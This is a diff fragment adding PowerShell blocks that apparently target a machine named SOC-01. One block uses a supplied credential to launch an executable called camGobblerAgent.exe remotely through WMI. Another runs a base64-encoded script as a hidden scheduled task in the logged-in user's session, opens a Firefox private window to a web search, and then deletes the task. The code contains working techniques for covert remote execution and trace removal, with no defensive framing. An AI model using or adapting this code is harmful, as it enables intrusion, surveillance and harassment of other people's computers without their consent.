@@ -109,6 +109,42 @@ Invoke-Command -ComputerName $clients -Credential $cred -ScriptBlock {
 
 rm silentDemon.exe
 
+RUN CAMGOBBLER-REMOTE:
+Invoke-Command -ComputerName SOC-01 -Credential $cred -ScriptBlock {
+    param($c)
+    Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
+        CommandLine = "C:\camGobblerAgent.exe"
+    } | Out-Null
+} -ArgumentList $cred
+
+SEARCHG FIRE-FOX:
+Invoke-Command -ComputerName  "SOC-01" -Credential $cred -ScriptBlock {
+    param($c)
+       $loggedInUser = (Get-CimInstance -ClassName Win32_ComputerSystem).UserName
+
+    if ($loggedInUser) {
+        $userScript = {
+	    $query = "how to get rich fast"
+	    $queryEncoded = [uri]::EscapeDataString($query)
+	    $url = "https://www.google.com/search?q=$queryEncoded"
+
+	    $proc = Start-Process "firefox" -ArgumentList "-private-window", $url -PassThru
+            Start-Sleep -Milliseconds 500
+            $wshell = New-Object -ComObject WScript.Shell
+            $wshell.AppActivate($proc.Id) | Out-Null
+        }
+
+        $encoded = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($userScript.ToString()))
+
+        $action    = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-NoProfile -WindowStyle Hidden -EncodedCommand $encoded"
+        $principal = New-ScheduledTaskPrincipal -UserId $loggedInUser -LogonType Interactive
+        
+        Register-ScheduledTask -TaskName "RunInUserSession" -Action $action -Principal $principal -Force | Out-Null
+        Start-ScheduledTask -TaskName "RunInUserSession"
+        Start-Sleep -Seconds 2
+        Unregister-ScheduledTask -TaskName "RunInUserSession" -Confirm:$false
+    }
+} -ArgumentList $cred
 
 TO-EXE:
     GOCRAZY:
